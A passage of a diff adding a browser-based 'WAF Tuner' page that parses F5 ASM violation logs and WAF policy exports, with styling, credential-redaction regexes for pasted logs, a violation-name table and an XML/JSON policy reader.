@@ -1,0 +1,796 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta http-equiv="Content-Security-Policy" content="default-src 'none'; script-src 'unsafe-inline'; style-src 'unsafe-inline'; img-src data: blob:; connect-src 'none'; form-action 'none'; base-uri 'none'">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>WAF Tuner</title>
+<style>/* The look the newer tool pages share: header, input panel, lists, tables, cards. Taken from the first tool pages. */
+:root{color-scheme:dark;--bg:#0b0d10;--pane:#11141a;--raise:#191d24;--line:#2a303a;--line2:#3d4653;--ink:#e8ebf0;--dim:#a0a9b6;--acc:#8fa2ff;--err:#ff6b81;--warn:#f3c26b;--info:#8fd3dc;--ok:#3ccf91;
+--mono:ui-monospace,"SF Mono",SFMono-Regular,Menlo,Consolas,"Liberation Mono",monospace;--ui:system-ui,-apple-system,"Segoe UI",Roboto,sans-serif}
+*{box-sizing:border-box;min-width:0}
+html,body{height:100%}
+body{margin:0;background:var(--bg);color:var(--ink);font:14px/1.5 var(--ui);display:flex;flex-direction:column;overflow:hidden}
+[hidden]{display:none!important}
+button,select,input,textarea{font:inherit;color:inherit}
+button,select,.btn{height:36px;padding:0 12px;background:var(--raise);border:1px solid var(--line);border-radius:6px;cursor:pointer;display:inline-flex;align-items:center;gap:7px;white-space:nowrap}
+button:hover,select:hover,.btn:hover{border-color:var(--line2);background:#20252e}
+button[aria-pressed=true],button[aria-expanded=true]{border-color:var(--acc);color:#fff}
+input[type=text],input[type=search]{height:36px;background:var(--bg);border:1px solid var(--line);border-radius:6px;padding:0 10px}
+:focus-visible{outline:2px solid var(--acc);outline-offset:1px}
+button svg,.btn svg{width:16px;height:16px;flex:none;fill:none;stroke:currentColor;stroke-width:1.8;stroke-linecap:round;stroke-linejoin:round}
+h1{font-size:16px;margin:0;font-weight:650;white-space:nowrap}
+h2{font-size:15px;margin:0;font-weight:650}h3{font-size:13px;margin:20px 0 8px;font-weight:600;color:var(--dim)}
+p{margin:0}.dim{color:var(--dim)}.mono,code{font-family:var(--mono);font-size:13px;overflow-wrap:anywhere}
+header{display:flex;align-items:center;gap:8px;padding:8px 12px;border-bottom:1px solid var(--line);background:var(--pane);flex-wrap:wrap}
+header h1{margin-right:4px}
+#views{display:flex;gap:4px;flex:none}#views button{background:none;border-color:transparent}#views button[aria-selected=true]{background:var(--raise);border-color:var(--line2);color:#fff}
+.cnt{font:12px var(--mono);padding:0 6px;border-radius:99px;background:#3a1620;color:#ffb3bf}.cnt.w{background:#3a2c10;color:var(--warn)}.cnt.z{background:#12301f;color:#9ee6c1}
+#find{display:flex;align-items:center;flex:1 1 140px;max-width:320px;position:relative}
+#q{width:100%;padding-right:64px}
+#hits{position:absolute;right:10px;font-size:13px;color:var(--dim);pointer-events:none}
+.sp{flex:1 0 0}
+details.menu{position:relative}details.menu summary{list-style:none}details.menu summary::-webkit-details-marker{display:none}
+details.menu>div{position:absolute;right:0;top:42px;z-index:30;background:var(--raise);border:1px solid var(--line2);border-radius:8px;padding:6px;display:grid;gap:2px;width:240px}
+details.menu>div button{justify-content:flex-start;border-color:transparent;background:none;width:100%}details.menu>div button:hover{background:#262c36}
+main{flex:1;min-height:0;display:flex;position:relative}
+aside{background:var(--pane);display:flex;flex-direction:column;min-height:0;flex:none}
+#cfg{width:330px;border-right:1px solid var(--line)}
+#ins{width:400px;border-left:1px solid var(--line)}
+#stage{flex:1;position:relative;display:flex;flex-direction:column;min-height:0}
+.ph{display:flex;align-items:center;gap:8px;padding:10px 12px;border-bottom:1px solid var(--line)}
+[role=tablist]{display:flex;flex:1;gap:4px}[role=tab]{background:none;border-color:transparent}[role=tab][aria-selected=true]{background:var(--raise);border-color:var(--line2)}
+#samples{display:grid;gap:6px;padding:12px;border-bottom:1px solid var(--line)}
+#samples button{height:auto;padding:7px 11px;display:grid;gap:0;text-align:left;white-space:normal;justify-items:start}
+#samples small{color:var(--dim);font-size:13px}
+#pCfg{display:flex;flex-direction:column;flex:1;min-height:0}
+#src{flex:1;min-height:120px;resize:none;border:0;background:#0d1014;padding:12px;font:13px/1.5 var(--mono);white-space:pre;tab-size:4;outline-offset:-2px}
+#stat{border-top:1px solid var(--line);padding:10px 12px;max-height:34%;overflow:auto;font-size:13px}
+#stat button{height:auto;padding:4px 0;background:none;border:0;text-align:left;white-space:normal;color:var(--warn);align-items:flex-start}
+#pObj{overflow:auto;flex:1;padding:8px 8px 16px}
+#pObj details{margin-top:6px}#pObj summary{cursor:pointer;padding:6px 8px;font-weight:600;font-size:13px;color:var(--dim);border-radius:6px}#pObj summary:hover{background:var(--raise)}
+#pObj summary span{font:12px var(--mono);margin-left:4px}
+.ol{list-style:none;margin:0;padding:0}
+.ol button{width:100%;height:auto;min-height:34px;padding:5px 8px 5px 10px;border-color:transparent;background:none;text-align:left;display:flex;align-items:center;gap:8px;white-space:normal}
+.ol button:hover{background:var(--raise)}.ol button[aria-current=true]{background:#232a36;border-color:var(--line2)}
+.ol b{font:500 13px/1.35 var(--mono);flex:1;overflow-wrap:anywhere}.ol small{color:var(--dim);font-size:12px}
+.dot{width:8px;height:8px;border-radius:50%;flex:none;background:var(--line2)}.dot.error{background:var(--err)}.dot.warn{background:var(--warn)}.dot.info{background:var(--info)}
+.view{flex:1;min-height:0;display:flex;flex-direction:column}
+#mapbar{display:flex;align-items:center;gap:8px;padding:8px 12px;border-bottom:1px solid var(--line);flex-wrap:wrap;font-size:13px}
+#mapbar .grp{display:flex;gap:4px}#mapbar .grp button{min-width:36px;justify-content:center}
+#scope{flex:1 1 220px;display:flex;align-items:center;gap:8px;flex-wrap:wrap}
+#mapw{flex:1;overflow:auto;background:var(--bg) radial-gradient(#1c2129 1px,transparent 1.2px) 0 0/24px 24px;position:relative}
+#mapw svg{display:block}
+#empty{position:absolute;inset:0;display:grid;place-content:center;justify-items:center;gap:10px;text-align:center;padding:24px;color:var(--dim)}
+#legend{display:flex;gap:10px;flex-wrap:wrap;color:var(--dim)}#legend span{display:inline-flex;align-items:center;gap:5px}#legend i{width:10px;height:10px;border-radius:3px}
+.pane{overflow:auto;flex:1;padding:16px;overflow-wrap:anywhere}
+#vIss .pane,#vRes .pane{max-width:1100px;width:100%}
+.chips{display:flex;gap:6px;flex-wrap:wrap;margin-bottom:14px}
+ul.iss{list-style:none;margin:0;padding:0;display:grid;gap:8px}
+ul.iss li{border:1px solid var(--line);border-left-width:4px;border-radius:6px;padding:10px 12px;display:grid;gap:6px;background:var(--pane)}
+ul.iss li.error{border-left-color:var(--err)}ul.iss li.warn{border-left-color:var(--warn)}ul.iss li.info{border-left-color:var(--info)}
+ul.iss .t{font-weight:600}ul.iss .fx{font-size:13px;color:#cfd6e0}ul.iss .fx::before{content:"Fix: ";color:var(--dim)}
+.sev{font:600 11px var(--mono);text-transform:uppercase;letter-spacing:.04em}.sev.error{color:var(--err)}.sev.warn{color:var(--warn)}.sev.info{color:var(--info)}
+.row{display:flex;align-items:center;gap:8px;flex-wrap:wrap}
+.link{height:auto;padding:0;border:0;background:none;color:var(--acc);font:13px/1.5 var(--mono);white-space:normal;text-align:left;overflow-wrap:anywhere;display:inline}.link:hover{background:none;text-decoration:underline}
+.tag{display:inline-flex;align-items:center;gap:6px;font-size:12px;padding:1px 9px;border:1px solid var(--line2);border-radius:99px;white-space:nowrap}.tag i{width:9px;height:9px;border-radius:3px}
+.tag.bad{border-color:#6b2a37;color:#ffb3bf}.tag.ok{border-color:#1d5a3e;color:#9ee6c1}
+dl{margin:0;border:1px solid var(--line);border-radius:6px;overflow:hidden}
+dl>div{display:grid;grid-template-columns:minmax(0,2fr) minmax(0,3fr);gap:10px;padding:6px 10px}dl>div+div{border-top:1px solid var(--line)}
+dt{color:var(--dim);font-size:13px}dd{margin:0;font:13px/1.5 var(--mono)}
+table{border-collapse:collapse;width:100%;font-size:13px}th{color:var(--dim);font-weight:500;text-align:left;white-space:nowrap}td .link{overflow-wrap:break-word;word-break:normal}td .tag{white-space:normal}th,td{padding:5px 8px;border-top:1px solid var(--line);vertical-align:top}td.n{font-family:var(--mono);color:var(--dim)}
+.tbl{border:1px solid var(--line);border-radius:6px;overflow:auto}.tbl tr:first-child th{border-top:0}
+pre{margin:0;font:13px/1.55 var(--mono);white-space:pre;overflow:auto;background:#0d1014;border:1px solid var(--line);border-radius:6px;padding:10px;max-height:440px;tab-size:4}
+.big{font:600 19px/1.3 var(--mono);overflow-wrap:anywhere}
+.k-c{color:#788494}.k-s{color:#b5d6a0}.k-k{color:#9db3ff}.k-n{color:#8fd3dc}.k-b{color:#7c8798}.k-d{color:#f2d28b}
+#rq{display:grid;grid-template-columns:minmax(0,1.6fr) minmax(0,.8fr) minmax(0,.8fr) minmax(0,1.6fr) minmax(0,1.3fr);gap:10px;align-items:end;margin-bottom:16px}#rq .w2{grid-column:span 2}#rq .ex{grid-column:span 3}
+#rq label{display:grid;gap:4px;font-size:13px;color:var(--dim)}#rq input,#rq select{width:100%;color:var(--ink)}
+.rgrid{display:grid;grid-template-columns:minmax(0,3fr) minmax(0,2fr);gap:16px;align-items:start}
+.ans{border:1px solid var(--line2);border-radius:8px;padding:12px 14px;background:var(--pane);margin-bottom:12px;display:grid;gap:6px}
+.ans.good{border-color:#1d5a3e}.ans.bad{border-color:#6b2a37}
+.ans .v{font:600 17px/1.4 var(--mono);overflow-wrap:anywhere}
+ol.tr{list-style:none;margin:0;padding:0;display:grid;gap:2px}
+ol.tr li{display:grid;grid-template-columns:22px minmax(0,1fr);gap:6px;padding:6px 8px;border-radius:6px;font-size:13.5px}
+ol.tr li::before{font:700 13px var(--mono);text-align:center}
+ol.tr li.ok::before{content:"✓";color:var(--ok)}ol.tr li.no::before{content:"✕";color:var(--err)}ol.tr li.info::before{content:"i";color:var(--info)}ol.tr li.end::before{content:"→";color:#fff}
+ol.tr li.end{background:var(--raise);font-weight:600}
+.hl{border:1px solid var(--line);border-radius:8px;padding:10px 12px;background:var(--pane)}
+.hl h3:first-child{margin-top:0}
+.hl label{display:flex;align-items:center;gap:8px;padding:3px 0;font:13px var(--mono);cursor:pointer}.hl label.off{color:var(--dim);cursor:default}
+.hl input{width:16px;height:16px;accent-color:#3ccf91}
+#tip{position:fixed;z-index:50;max-width:min(420px,calc(100vw - 24px));background:#1d222b;border:1px solid var(--line2);border-radius:8px;padding:8px 10px;pointer-events:none;box-shadow:0 8px 28px #000a;font-size:13px}
+#toast{position:fixed;left:50%;bottom:24px;transform:translateX(-50%);background:#e8ebf0;color:#12151a;border-radius:8px;padding:9px 14px;z-index:60;max-width:90vw}
+#drop{position:fixed;inset:10px;border:2px dashed var(--acc);border-radius:12px;background:#0b0d10e8;z-index:70;display:grid;place-content:center;font-size:20px;pointer-events:none}
+.x{display:none}
+@media(max-width:1380px){#cfg{width:300px}#ins{width:360px}}
+@media(max-width:1000px){aside{position:absolute;top:0;bottom:0;z-index:20;box-shadow:0 0 40px #000c}#cfg{left:0;width:min(360px,100%)}#ins{right:0;width:min(400px,100%)}.x{display:inline-flex}.sp{display:none}.rgrid{grid-template-columns:1fr}#rq{grid-template-columns:1fr 1fr}#rq .w2,#rq .ex{grid-column:1/-1}}
+@media(max-width:820px){.lbl{display:none}}
+@media(max-width:640px){#ins{top:34%;width:100%;border-left:0;border-top:1px solid var(--line2)}.lbl{display:none}header h1{flex:1 0 calc(100% - 60px)}#q{font-size:16px}header button,header .btn,#q{height:40px}#find{flex-basis:100%;max-width:none;order:9}#views{order:8;flex:1 0 100%}#views button{flex:1;justify-content:center}#legend{display:none}}
+.embed header h1{display:none}
+#cfg{width:340px}#cfg textarea{flex:1;min-height:120px;resize:none;border:0;background:#0d1014;padding:12px;font:13px/1.5 var(--mono);white-space:pre;outline-offset:-2px}.lb{flex:1;margin:0;font-size:14px}
+.mt{display:grid;justify-items:center;gap:10px;text-align:center;padding:60px 24px;color:var(--dim)}
+.sum{display:flex;gap:8px 22px;flex-wrap:wrap;align-items:baseline;margin-bottom:16px}.sum b{font:600 26px/1.1 var(--mono)}.sum .fp b{color:var(--ok)}.sum .look b{color:var(--warn)}.sum .attack b{color:var(--err)}
+.sec{margin:26px 0 10px;color:var(--ink);font-size:15px}.sec:first-of-type{margin-top:0}.sec+.dim{margin:-4px 0 10px}
+.gs{list-style:none;margin:0;padding:0;display:grid;gap:8px;max-width:1100px}
+.gs>li{border:1px solid var(--line);border-left:4px solid var(--line2);border-radius:8px;background:var(--pane);padding:12px 14px;display:grid;gap:8px}.gs>li.fp{border-left-color:var(--ok)}.gs>li.look{border-left-color:var(--warn)}.gs>li.attack{border-left-color:var(--err)}
+.hd{display:flex;gap:6px 10px;align-items:baseline;flex-wrap:wrap}.hd h3{margin:0;font-size:14.5px;color:var(--ink);font-weight:600;overflow-wrap:anywhere}.at{font:13px/1.5 var(--mono);color:#cfd6e0;overflow-wrap:anywhere}
+.why{margin:0;padding:0;list-style:none;font-size:13.5px;display:grid;gap:3px}.why li{padding-left:20px;position:relative}.why li::before{position:absolute;left:2px;content:"·";color:var(--dim);font-weight:700}.why li.fp::before{content:"✓";color:var(--ok)}.why li.attack::before{content:"!";color:var(--err)}
+.ex{border:1px solid var(--line);border-radius:6px;background:#0d1014;padding:10px 12px;display:grid;gap:6px}.ex p{font-size:13.5px}.ex .ck{display:flex;gap:8px;align-items:center;cursor:pointer;font-weight:600}.ex input{width:16px;height:16px;accent-color:var(--acc);flex:none}
+.warn{color:var(--warn)}.gs details>summary{cursor:pointer;color:var(--dim);font-size:13px}
+.rq{list-style:none;margin:8px 0 0;padding:0;display:grid;gap:6px}.rq li{border-top:1px solid var(--line);padding-top:6px;font:13px/1.5 var(--mono);overflow-wrap:anywhere}.rq mark{background:#4a1a24;color:#ffd0d8;border-radius:3px;padding:0 2px}
+.acts{display:flex;gap:8px;flex-wrap:wrap}.acts button{height:32px}
+.v{font:600 11px var(--mono);padding:2px 7px;border-radius:5px;white-space:nowrap;background:#222833;color:#cfd6e0}
+.box{border:1px solid var(--line);border-radius:8px;background:var(--pane);padding:14px;display:grid;gap:8px;margin-bottom:14px;max-width:1100px}.box.bad{border-color:#6b2a37}.box ol{margin:0;padding-left:20px;display:grid;gap:4px}
+#excs pre{max-width:1100px}#toast{white-space:normal}
+@media(max-width:640px){#cfg{width:100%}}
+</style>
+<script>if (window.self !== window.top) document.documentElement.classList.add("embed")</script>
+</head>
+<body>
+<header>
+  <button id="tCfg" aria-controls="cfg" aria-label="Log panel"><svg viewBox="0 0 24 24" aria-hidden="true"><rect x="3" y="4" width="18" height="16" rx="2"/><path d="M9 4v16"/></svg><span class="lbl">Log</span></button>
+  <h1>WAF Tuner</h1>
+  <div id="views" role="tablist" aria-label="View"><button role="tab" data-v="groups" aria-controls="v_groups" id="t_groups">Groups</button><button role="tab" data-v="excs" aria-controls="v_excs" id="t_excs">Exceptions</button></div>
+  <span class="sp"></span>
+  <details class="menu" id="exp"><summary class="btn"><svg viewBox="0 0 24 24" aria-hidden="true"><path d="M12 4v11M7 11l5 5 5-5M4 20h16"/></svg><span class="lbl">Save</span></summary><div><button id="xJson">Policy modifications (JSON)</button><button id="xMd">Report (Markdown)</button></div></details>
+</header>
+<main>
+  <aside id="cfg" aria-label="Log">
+    <div class="ph"><h2 style="flex:1">Violation log</h2><button class="x" data-close="cfg">Close</button></div>
+    <div id="samples"></div>
+    <div class="ph"><h3 class="lb" id="l1">Log lines</h3><label class="btn" for="file"><svg viewBox="0 0 24 24"><path d="M12 20V9M7 13l5-5 5 5M4 4h16"/></svg>Open</label><input id="file" type="file" accept=".log,.txt,.csv,.cef,text/plain" style="position:absolute;opacity:0;width:1px;height:1px" aria-label="Open a log file"><button id="clear">Clear</button></div>
+    <textarea id="src" aria-labelledby="l1" spellcheck="false" autocomplete="off" autocapitalize="off" wrap="off" placeholder="Paste ASM log lines from your syslog server or SIEM: key-value pairs, ArcSight CEF, or CSV with a header line"></textarea>
+    <div id="stat" aria-live="polite"></div>
+  </aside>
+  <section id="stage" aria-label="WAF Tuner"><div class="view" id="v_groups" role="tabpanel" aria-labelledby="t_groups"><div class="pane wide" tabindex="0" id="groups"></div></div><div class="view" id="v_excs" role="tabpanel" aria-labelledby="t_excs" hidden><div class="pane wide" tabindex="0" id="excs"></div></div></section>
+</main>
+<div id="toast" role="status" hidden></div><div id="drop" hidden>Drop a log file</div>
+<script>
+{
+const SECRETS = [[/\b((?:proxy-)?authorization|set-cookie|cookie|x-api-key|x-auth-token|x-f5-auth-token)(["']?\s*[:=]\s*["']?)(?!\[REDACTED\])[^\s"'][^"'\r\n]*/gi, '$1$2[REDACTED]'], [/\b(api[-_]?key|access[-_]?token|refresh[-_]?token|id[-_]?token|client[-_]?secret|password|passwd|secret|token)(["']?\s*[:=]\s*["']?)(?!\[REDACTED\])[^\s"',;&]+/gi, '$1$2[REDACTED]'], [/\bbearer\s+(?!\[REDACTED\])[\w.~+/=-]{8,}/gi, 'Bearer [REDACTED]'], [/\beyJ[\w-]{8,}\.[\w-]{8,}(?:\.[\w-]*)?/g, '[REDACTED]'], [/(:\/\/)[^\s/:@]+:[^\s/@]+@/g, '$1[REDACTED]@'], [/(\s-u\s+|\s--user\s+)(["']?)[^\s"':]+:[^\s"']+/g, '$1$2[REDACTED]']];
+const dropSecrets = t => SECRETS.reduce((s, [re, to]) => s.replace(re, to), String(t));
+const WAF = (() => {
+/* ---------- 1. Reading a WAF policy ----------
+ * Reads F5 Advanced WAF / ASM policies exported as JSON (the declarative format, also used by
+ * NGINX App Protect, and BIG-IP's full JSON export) and, best effort, classic XML exports.
+ * Everything is turned into one plain model so the checks do not care which format came in.
+ */
+const plural = (n, w, ws) => `${n} ${n === 1 ? w : ws || w + 's'}`;
+const VIOL = {
+  VIOL_ATTACK_SIGNATURE: 'Attack signature detected', VIOL_EVASION: 'Evasion technique detected', VIOL_HTTP_PROTOCOL: 'HTTP protocol compliance failed', VIOL_THREAT_CAMPAIGN: 'Threat campaign detected',
+  VIOL_RATING_THREAT: 'Request is likely a threat (violation rating 4-5)', VIOL_RATING_NEED_EXAMINATION: 'Request needs examination (violation rating 3)', VIOL_BLACKLISTED_IP: 'IP address is in the deny list',
+  VIOL_FILETYPE: 'Illegal file type', VIOL_METHOD: 'Illegal method', VIOL_URL: 'Illegal URL', VIOL_URL_LENGTH: 'Illegal URL length', VIOL_URL_METACHAR: 'Illegal meta character in URL', VIOL_URL_CONTENT_TYPE: 'Illegal request content type',
+  VIOL_PARAMETER: 'Illegal parameter', VIOL_PARAMETER_VALUE_METACHAR: 'Illegal meta character in value', VIOL_PARAMETER_NAME_METACHAR: 'Illegal meta character in parameter name', VIOL_PARAMETER_VALUE_LENGTH: 'Illegal parameter value length',
+  VIOL_PARAMETER_DATA_TYPE: 'Illegal parameter data type', VIOL_PARAMETER_STATIC_VALUE: 'Illegal static parameter value', VIOL_PARAMETER_EMPTY_VALUE: 'Illegal empty parameter value', VIOL_PARAMETER_REPEATED: 'Illegal repeated parameter name',
+  VIOL_PARAMETER_MULTIPART_NULL_VALUE: 'Null in multi-part parameter value', VIOL_PARAMETER_VALUE_BASE64: 'Illegal Base64 value', VIOL_PARAMETER_NUMERIC_VALUE: 'Illegal parameter numeric value',
+  VIOL_COOKIE_MODIFIED: 'Modified domain cookie(s)', VIOL_COOKIE_MALFORMED: 'Cookie not RFC-compliant', VIOL_COOKIE_LENGTH: 'Illegal cookie length', VIOL_ASM_COOKIE_MODIFIED: 'Modified ASM cookie', VIOL_COOKIE_EXPIRED: 'Expired timestamp',
+  VIOL_HEADER_LENGTH: 'Illegal header length', VIOL_HEADER_METACHAR: 'Illegal meta character in header', VIOL_HEADER_REPEATED: 'Illegal repeated header', VIOL_MANDATORY_HEADER: 'Mandatory HTTP header is missing',
+  VIOL_REQUEST_MAX_LENGTH: 'Request length exceeds defined buffer size', VIOL_REQUEST_LENGTH: 'Illegal request length', VIOL_POST_DATA_LENGTH: 'Illegal POST data length', VIOL_QUERY_STRING_LENGTH: 'Illegal query string length',
+  VIOL_JSON_MALFORMED: 'Malformed JSON data', VIOL_JSON_FORMAT: 'JSON data does not comply with format settings', VIOL_XML_MALFORMED: 'Malformed XML data', VIOL_XML_FORMAT: 'XML data does not comply with format settings',
+  VIOL_DATA_GUARD: 'Data Guard: information leakage detected', VIOL_BRUTE_FORCE: 'Brute force attack detected', VIOL_CSRF: 'CSRF attack detected', VIOL_MANDATORY_PARAMETER: 'Mandatory parameter is missing',
+  VIOL_HTTP_RESPONSE_STATUS: 'Illegal HTTP status in response', VIOL_ENCODING: 'Failed to convert character', VIOL_LOGIN_URL_BYPASSED: 'Login URL bypassed', VIOL_LOGIN_URL_EXPIRED: 'Login URL expired',
+  VIOL_GEOLOCATION: 'Access from disallowed geolocation', VIOL_MALICIOUS_IP: 'Access from malicious IP address', VIOL_FILE_UPLOAD: 'Disallowed file upload content detected', VIOL_FILE_UPLOAD_IN_BODY: 'Disallowed file upload content in body',
+  VIOL_REDIRECT: 'Illegal redirection attempt', VIOL_DYNAMIC_SESSION: 'Illegal session ID in URL', VIOL_FLOW: 'Illegal flow to URL', VIOL_GRAPHQL_MALFORMED: 'Malformed GraphQL data',
+};
+// Violations a policy in blocking mode should block, or it gives little protection.
+const KEY_VIOL = ['VIOL_ATTACK_SIGNATURE', 'VIOL_EVASION', 'VIOL_HTTP_PROTOCOL', 'VIOL_THREAT_CAMPAIGN', 'VIOL_RATING_THREAT', 'VIOL_BLACKLISTED_IP', 'VIOL_REQUEST_MAX_LENGTH', 'VIOL_ASM_COOKIE_MODIFIED', 'VIOL_FILETYPE', 'VIOL_METHOD', 'VIOL_MALICIOUS_IP'];
+const SENSITIVE = /pass(word|wd|phrase)?|pwd|secret|token|otp|pin\b|ssn|card|cvv|cvc/i;
+
+/* Small XML reader: elements, attributes, text, CDATA. Enough for policy exports. */
+function parseXml(s) {
+  const root = { tag: '#root', attrs: {}, kids: [], text: '' }, stack = [root];
+  const ent = t => t.replace(/&(lt|gt|amp|quot|apos|#\d+|#x[0-9a-f]+);/gi, (m, e) => ({ lt: '<', gt: '>', amp: '&', quot: '"', apos: "'" }[e.toLowerCase()] || (e[1] === 'x' || e[1] === 'X' ? String.fromCodePoint(parseInt(e.slice(2), 16)) : String.fromCodePoint(+e.slice(1)))));
+  const re = /<!\[CDATA\[([\s\S]*?)\]\]>|<!--[\s\S]*?-->|<\?[\s\S]*?\?>|<!DOCTYPE[^>]*>|<\/\s*([\w:.-]+)\s*>|<([\w:.-]+)((?:\s+[\w:.-]+\s*=\s*(?:"[^"]*"|'[^']*'))*)\s*(\/?)>|([^<]+)/gi;
+  let m;
+  while ((m = re.exec(s))) {
+    const top = stack[stack.length - 1];
+    if (m[1] !== undefined) top.text += m[1];
+    else if (m[2]) { if (stack.length > 1) stack.pop(); }
+    else if (m[3]) {
+      const el = { tag: m[3], attrs: {}, kids: [], text: '' };
+      for (const a of (m[4] || '').matchAll(/([\w:.-]+)\s*=\s*(?:"([^"]*)"|'([^']*)')/g)) el.attrs[a[1]] = ent(a[2] !== undefined ? a[2] : a[3]);
+      top.kids.push(el); if (!m[5]) stack.push(el);
+    } else if (m[6] !== undefined && m[6].trim()) top.text += ent(m[6]);
+  }
+  if (stack.length > 1) throw new Error(`The XML ends before <${stack[stack.length - 1].tag}> is closed.`);
+  return root;
+}
+const xAll = (el, tag, out = []) => { for (const k of el.kids) { if (k.tag === tag) out.push(k); xAll(k, tag, out); } return out; };
+const xVal = (el, ...names) => { for (const n of names) { if (el.attrs[n] !== undefined) return el.attrs[n]; const k = el.kids.find(c => c.tag === n); if (k) return k.text.trim(); } return undefined; };
+const xBool = v => v === undefined ? undefined : /^(true|yes|enabled|1|on)$/i.test(String(v).trim());
+
+const jb = v => v === undefined || v === null ? undefined : typeof v === 'boolean' ? v : /^(true|yes|enabled|1)$/i.test(String(v));
+const arr = v => Array.isArray(v) ? v : v ? [v] : [];
+function fromJson(j) {
+  const p = j.policy || j, bs = p['blocking-settings'] || p.blockingSettings || {}, ss = p['signature-settings'] || p.signatureSettings || {};
+  const ent = (l, f) => arr(l).map(f);
+  return {
+    src: 'json', raw: j, name: p.name || p.fullPath || '(unnamed)', template: (p.template && (p.template.name || p.template)) || '', mode: p.enforcementMode || '', lang: p.applicationLanguage || '',
+    description: p.description || '', learning: (p['policy-builder'] || p.policyBuilder || {}).learningMode || '', sigStaging: jb(ss.signatureStaging),
+    violations: ent(bs.violations, v => ({ name: v.name || '', desc: v.description || VIOL[v.name] || '', alarm: jb(v.alarm), block: jb(v.block), learn: jb(v.learn) })),
+    evasions: ent(bs.evasions, v => ({ name: v.description || v.name || '', enabled: jb(v.enabled) })),
+    protocols: ent(bs['http-protocols'] || bs.httpProtocols, v => ({ name: v.description || v.name || '', enabled: jb(v.enabled) })),
+    sets: ent(p['signature-sets'] || p.signatureSets, s => ({ name: s.name || (s.signatureSet && s.signatureSet.name) || '', alarm: jb(s.alarm), block: jb(s.block), learn: jb(s.learn) })),
+    sigs: ent(p.signatures, s => ({ id: String(s.signatureId || s.id || ''), name: s.name || '', enabled: jb(s.enabled), staged: jb(s.performStaging) })),
+    urls: ent(p.urls, u => ({ name: u.name, type: u.type || (/[*?]/.test(u.name) ? 'wildcard' : 'explicit'), protocol: u.protocol || '', method: u.method || '', allowed: jb(u.isAllowed), staging: jb(u.performStaging), sigCheck: jb(u.attackSignaturesCheck), overrides: arr(u.signatureOverrides).length })),
+    params: ent(p.parameters, q => ({ name: q.name, type: q.type || (/[*?]/.test(q.name) ? 'wildcard' : 'explicit'), level: q.level || '', staging: jb(q.performStaging), sigCheck: jb(q.attackSignaturesCheck), sensitive: jb(q.sensitiveParameter), valueType: q.valueType || '', dataType: q.dataType || '', overrides: arr(q.signatureOverrides).length })),
+    filetypes: ent(p.filetypes || p.fileTypes, f => ({ name: f.name, type: f.type || (/[*?]/.test(f.name) ? 'wildcard' : 'explicit'), allowed: jb(f.allowed), staging: jb(f.performStaging) })),
+    headers: ent(p.headers, h => ({ name: h.name, type: h.type || 'explicit', sigCheck: jb(h.checkSignatures), mandatory: jb(h.mandatory) })),
+    cookies: ent(p.cookies, c => ({ name: c.name, type: c.type || 'explicit', staging: jb(c.performStaging), enforcement: c.enforcementType || '', sigCheck: jb(c.attackSignaturesCheck) })),
+    methods: arr(p.methods).map(m => typeof m === 'string' ? m : m.name).filter(Boolean),
+    ips: ent(p['whitelist-ips'] || p['allowlist-ips'] || p.whitelistIps || p.ipAddressExceptions, x => ({ ip: x.ipAddress || '', mask: x.ipMask || '', block: x.blockRequests || '', neverLog: jb(x.neverLogRequests), ignoreAnomalies: jb(x.ignoreAnomalies), ignoreIpReputation: jb(x.ignoreIpReputation) })),
+    trustXff: jb((p.general || {}).trustXff), xffHeaders: arr((p.general || {}).customXffHeaders),
+    dataGuard: p['data-guard'] || p.dataGuard ? jb((p['data-guard'] || p.dataGuard).enabled) : undefined,
+    bruteForce: arr(p['brute-force-attack-preventions'] || p.bruteForceAttackPreventions).length, loginPages: arr(p['login-pages'] || p.loginPages).length,
+    serverTech: arr(p['server-technologies'] || p.serverTechnologies).map(t => t.serverTechnologyName || t.name).filter(Boolean),
+    responsePages: arr(p['response-pages'] || p.responsePages).length, botDefense: p['bot-defense'] ? jb(p['bot-defense'].settings ? p['bot-defense'].settings.isEnabled : p['bot-defense'].isEnabled) : undefined,
+    threatCampaigns: arr(p['threat-campaigns'] || p.threatCampaigns).length,
+  };
+}
+function fromXml(x) {
+  const pol = xAll(x, 'policy')[0] || x, first = (t) => xAll(pol, t)[0];
+  const txt = (...tags) => { for (const t of tags) { const e = first(t); if (e && e.text.trim()) return e.text.trim(); } return ''; };
+  const rows = (tags, f) => tags.flatMap(t => xAll(pol, t)).map(f);
+  const nm = e => xVal(e, 'name', 'id') || e.text.trim();
+  return {
+    src: 'xml', raw: null, name: pol.attrs.name || txt('name') || '(unnamed)', template: txt('template', 'policy_template'), mode: txt('enforcement_mode', 'enforcementMode'), lang: txt('encoding', 'application_language'),
+    description: txt('description'), learning: txt('learning_mode', 'policy_builder_learning_mode'), sigStaging: xBool(txt('signature_staging', 'staging_enabled', 'enable_staging') || undefined),
+    violations: rows(['violation'], e => { const c = [e.attrs.id, e.attrs.name, xVal(e, 'name')], n = c.find(x => /^VIOL_/.test(x || '')) || c.find(Boolean) || ''; return { name: n, desc: VIOL[n] || xVal(e, 'description') || '', alarm: xBool(xVal(e, 'alarm')), block: xBool(xVal(e, 'block')), learn: xBool(xVal(e, 'learn')) }; }),
+    evasions: rows(['evasion', 'evasion_setting'], e => ({ name: xVal(e, 'description', 'name') || '', enabled: xBool(xVal(e, 'enabled')) })),
+    protocols: rows(['http_protocol', 'http_protocol_compliance_check'], e => ({ name: xVal(e, 'description', 'name') || '', enabled: xBool(xVal(e, 'enabled')) })),
+    sets: rows(['signature_set'], e => ({ name: xVal(e, 'name') || (e.kids.find(k => k.tag === 'set') || { attrs: {} }).attrs.name || '', alarm: xBool(xVal(e, 'alarm')), block: xBool(xVal(e, 'block')), learn: xBool(xVal(e, 'learn')) })).filter(s => s.name),
+    sigs: rows(['signature'], e => ({ id: String(xVal(e, 'signature_id', 'id') || ''), name: xVal(e, 'name') || '', enabled: xBool(xVal(e, 'enabled')), staged: xBool(xVal(e, 'in_staging', 'perform_staging', 'staging')) })).filter(s => s.id),
+    urls: rows(['url'], e => ({ name: nm(e), type: xVal(e, 'type') || 'explicit', protocol: xVal(e, 'protocol') || '', method: xVal(e, 'method') || '', allowed: xBool(xVal(e, 'is_allowed', 'allowed')), staging: xBool(xVal(e, 'perform_staging', 'in_staging')), sigCheck: xBool(xVal(e, 'check_signatures', 'attack_signatures_check')), overrides: 0 })),
